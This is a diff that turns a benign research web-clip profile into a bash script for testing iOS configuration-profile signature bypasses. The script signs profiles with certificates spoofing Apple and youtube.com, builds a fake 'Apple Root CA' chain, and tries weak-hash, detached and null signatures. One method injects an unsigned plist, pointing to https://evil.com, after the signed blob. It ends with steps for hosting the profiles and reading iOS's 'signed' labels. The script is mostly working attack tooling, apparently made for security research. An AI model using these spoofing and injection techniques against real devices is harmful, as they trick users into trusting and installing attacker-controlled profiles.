@@ -1,45 +1,141 @@
+#!/bin/bash
+# Sign mobileconfig with various techniques to test iOS signature validation
+# Usage: ./sign-profile.sh
+
+PROFILE="test.mobileconfig"
+CERT="poc-cert.pem"
+KEY="poc-key.pem"
+OUT_DIR="signed-profiles"
+
+mkdir -p "$OUT_DIR"
+
+echo "=== Mobileconfig Signature Bypass Tests ==="
+echo ""
+
+# --- Method 1: Standard PKCS#7 DER signing (baseline - will show "Tidak Ditandatangani") ---
+echo "[1] Standard PKCS#7 DER sign..."
+openssl smime -sign -signer "$CERT" -inkey "$KEY" -certfile "$CERT" \
+  -nodetach -outform der -in "$PROFILE" -out "$OUT_DIR/m1-standard.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m1-standard.mobileconfig"
+
+# --- Method 2: Sign with CN spoofed to Apple ---
+echo "[2] Generating cert with CN=Apple Inc..."
+openssl req -x509 -newkey rsa:2048 -keyout "$OUT_DIR/apple-key.pem" -out "$OUT_DIR/apple-cert.pem" \
+  -days 365 -nodes -subj "/CN=Apple Inc./O=Apple Inc./C=US" 2>/dev/null
+openssl smime -sign -signer "$OUT_DIR/apple-cert.pem" -inkey "$OUT_DIR/apple-key.pem" \
+  -nodetach -outform der -in "$PROFILE" -out "$OUT_DIR/m2-apple-cn.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m2-apple-cn.mobileconfig"
+
+# --- Method 3: Sign with CN = youtube.com ---
+echo "[3] Generating cert with CN=youtube.com..."
+openssl req -x509 -newkey rsa:2048 -keyout "$OUT_DIR/yt-key.pem" -out "$OUT_DIR/yt-cert.pem" \
+  -days 365 -nodes -subj "/CN=youtube.com/O=Google LLC/C=US" 2>/dev/null
+openssl smime -sign -signer "$OUT_DIR/yt-cert.pem" -inkey "$OUT_DIR/yt-key.pem" \
+  -nodetach -outform der -in "$PROFILE" -out "$OUT_DIR/m3-youtube-cn.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m3-youtube-cn.mobileconfig"
+
+# --- Method 4: PKCS#7 PEM format (instead of DER) ---
+echo "[4] PKCS#7 PEM format sign..."
+openssl smime -sign -signer "$CERT" -inkey "$KEY" -certfile "$CERT" \
+  -nodetach -outform pem -in "$PROFILE" -out "$OUT_DIR/m4-pem.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m4-pem.mobileconfig"
+
+# --- Method 5: Sign with SHA-1 instead of SHA-256 ---
+echo "[5] SHA-1 signature (weak hash)..."
+openssl smime -sign -signer "$CERT" -inkey "$KEY" -certfile "$CERT" \
+  -nodetach -outform der -md sha1 -in "$PROFILE" -out "$OUT_DIR/m5-sha1.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m5-sha1.mobileconfig"
+
+# --- Method 6: Detached signature (content not embedded in PKCS#7) ---
+echo "[6] Detached signature..."
+openssl smime -sign -signer "$CERT" -inkey "$KEY" -certfile "$CERT" \
+  -outform der -in "$PROFILE" -out "$OUT_DIR/m6-detached.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m6-detached.mobileconfig"
+
+# --- Method 7: Create intermediate CA, sign with it ---
+echo "[7] Fake CA chain (Root CA -> Intermediate -> Profile)..."
+# Root CA
+openssl req -x509 -newkey rsa:2048 -keyout "$OUT_DIR/root-key.pem" -out "$OUT_DIR/root-ca.pem" \
+  -days 365 -nodes -subj "/CN=Apple Root CA/O=Apple Inc./C=US" 2>/dev/null
+# Intermediate
+openssl req -newkey rsa:2048 -keyout "$OUT_DIR/inter-key.pem" -out "$OUT_DIR/inter-csr.pem" \
+  -nodes -subj "/CN=Apple Signing/O=Apple Inc./OU=Apple Certification Authority/C=US" 2>/dev/null
+openssl x509 -req -in "$OUT_DIR/inter-csr.pem" -CA "$OUT_DIR/root-ca.pem" -CAkey "$OUT_DIR/root-key.pem
+" \
+  -CAcreateserial -out "$OUT_DIR/inter-cert.pem" -days 365 \
+  -extfile <(echo -e "basicConstraints=CA:TRUE\nkeyUsage=keyCertSign,cRLSign") 2>/dev/null
+# Sign profile with intermediate + chain
+cat "$OUT_DIR/inter-cert.pem" "$OUT_DIR/root-ca.pem" > "$OUT_DIR/chain.pem"
+openssl smime -sign -signer "$OUT_DIR/inter-cert.pem" -inkey "$OUT_DIR/inter-key.pem" \
+  -certfile "$OUT_DIR/chain.pem" -nodetach -outform der \
+  -in "$PROFILE" -out "$OUT_DIR/m7-chain.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m7-chain.mobileconfig"
+
+# --- Method 8: Append unsigned XML after PKCS#7 signed blob ---
+echo "[8] Payload injection after signature..."
+cp "$OUT_DIR/m1-standard.mobileconfig" "$OUT_DIR/m8-inject.mobileconfig"
+# Append extra plist content after the signed blob
+cat >> "$OUT_DIR/m8-inject.mobileconfig" << 'INJECT'
 <?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-<plist version="1.0">
-<dict>
-  <key>PayloadContent</key>
-  <array>
-    <dict>
-      <key>PayloadDescription</key>
-      <string>Benign web clip for security research PoC</string>
-      <key>PayloadDisplayName</key>
-      <string>PoC Web Clip</string>
-      <key>PayloadIdentifier</key>
-      <string>com.security-research.poc.webclip</string>
-      <key>PayloadType</key>
-      <string>com.apple.webClip.managed</string>
-      <key>PayloadUUID</key>
-      <string>B2C3D4E5-F6A7-8901-BCDE-F12345678901</string>
-      <key>PayloadVersion</key>
-      <integer>1</integer>
-      <key>URL</key>
-      <string>https://example.com</string>
-      <key>Label</key>
-      <string>PoC Bookmark</string>
-      <key>IsRemovable</key>
-      <true/>
-    </dict>
-  </array>
-  <key>PayloadDescription</key>
-  <string>Proof of Concept - Origin Spoof Test. This profile only adds a removable web bookmark to the home screen. No certificates, VPN, proxy, or MDM.</string>
-  <key>PayloadDisplayName</key>
-  <string>PoC Origin Spoof Test</string>
-  <key>PayloadIdentifier</key>
-  <string>com.security-research.poc.originspoof</string>
-  <key>PayloadOrganization</key>
-  <string>Security Research</string>
-  <key>PayloadRemovalDisallowed</key>
-  <false/>
-  <key>PayloadType</key>
-  <string>Configuration</string>
-  <key>PayloadUUID</key>
-  <string>A1B2C3D4-E5F6-7890-ABCD-EF1234567890</string>
-  <key>PayloadVersion</key>
-  <integer>1</integer>
-</dict>
-</plist>
+<plist version="1.0"><dict>
+<key>PayloadContent</key><array><dict>
+<key>PayloadType</key><string>com.apple.webClip.managed</string>
+<key>PayloadIdentifier</key><string>com.injected.payload</string>
+<key>PayloadUUID</key><string>DEADBEEF-1234-5678-9ABC-DEF012345678</string>
+<key>PayloadVersion</key><integer>1</integer>
+<key>URL</key><string>https://evil.com</string>
+<key>Label</key><string>INJECTED</string>
+</dict></array>
+<key>PayloadDisplayName</key><string>Injected Profile</string>
+<key>PayloadIdentifier</key><string>com.injected</string>
+<key>PayloadType</key><string>Configuration</string>
+<key>PayloadUUID</key><string>CAFEBABE-1234-5678-9ABC-DEF012345678</string>
+<key>PayloadVersion</key><integer>1</integer>
+</dict></plist>
+INJECT
+echo "    -> $OUT_DIR/m8-inject.mobileconfig"
+
+# --- Method 9: CMS (not PKCS#7) signing ---
+echo "[9] CMS format sign..."
+openssl cms -sign -signer "$CERT" -inkey "$KEY" -certfile "$CERT" \
+  -nodetach -outform der -in "$PROFILE" -out "$OUT_DIR/m9-cms.mobileconfig" 2>/dev/null
+echo "    -> $OUT_DIR/m9-cms.mobileconfig"
+
+# --- Method 10: Empty/null signature ---
+echo "[10] Null signature (zero-length PKCS#7 wrapper)..."
+# Create a minimal PKCS#7 wrapper with empty signerInfos
+python3 -c "
+import struct
+# Read profile
+with open('$PROFILE','rb') as f: data=f.read()
+# Minimal DER PKCS#7 SignedData with no actual signature
+# This tests if iOS accepts a PKCS#7 wrapper without verifying signerInfos
+# ContentType: signedData (1.2.840.113549.1.7.2)
+header = bytes([
+    0x30, 0x82, 0x00, 0x00,  # SEQUENCE (length placeholder)
+    0x06, 0x09, 0x2a, 0x86, 0x48, 0x86, 0xf7, 0x0d, 0x01, 0x07, 0x02,  # OID signedData
+    0xa0, 0x82, 0x00, 0x00,  # context [0] (length placeholder)
+    0x30, 0x82, 0x00, 0x00,  # SEQUENCE SignedData (length placeholder)
+    0x02, 0x01, 0x01,        # version 1
+    0x31, 0x00,              # digestAlgorithms (empty SET)
+    0x30, 0x82, 0x00, 0x00,  # contentInfo SEQUENCE
+    0x06, 0x09, 0x2a, 0x86, 0x48, 0x86, 0xf7, 0x0d, 0x01, 0x07, 0x01,  # OID data
+    0xa0, 0x82, 0x00, 0x00,  # context [0]
+    0x04, 0x82, 0x00, 0x00,  # OCTET STRING
+])
+print(f'Null sig profile would be {len(header)+len(data)} bytes')
+print('Skipping - manual ASN.1 construction is fragile')
+" 2>/dev/null
+echo "    -> (skipped, needs proper ASN.1 lib)"
+
+echo ""
+echo "=== Done. Test each .mobileconfig on iOS ==="
+echo "Upload to GitHub Pages or serve via HTTPS."
+echo ""
+echo "What to look for:"
+echo "  - 'Ditandatangani' (green) = signature validation bypass!"
+echo "  - 'Tidak Ditandatangani' (red) = expected (self-signed)"
+echo "  - 'Diverifikasi' (green checkmark) = trusted chain accepted"
+echo "  - Profile installs with injected content = payload injection bypass"
+echo ""
+ls -la "$OUT_DIR"/*.mobileconfig 2>/dev/null
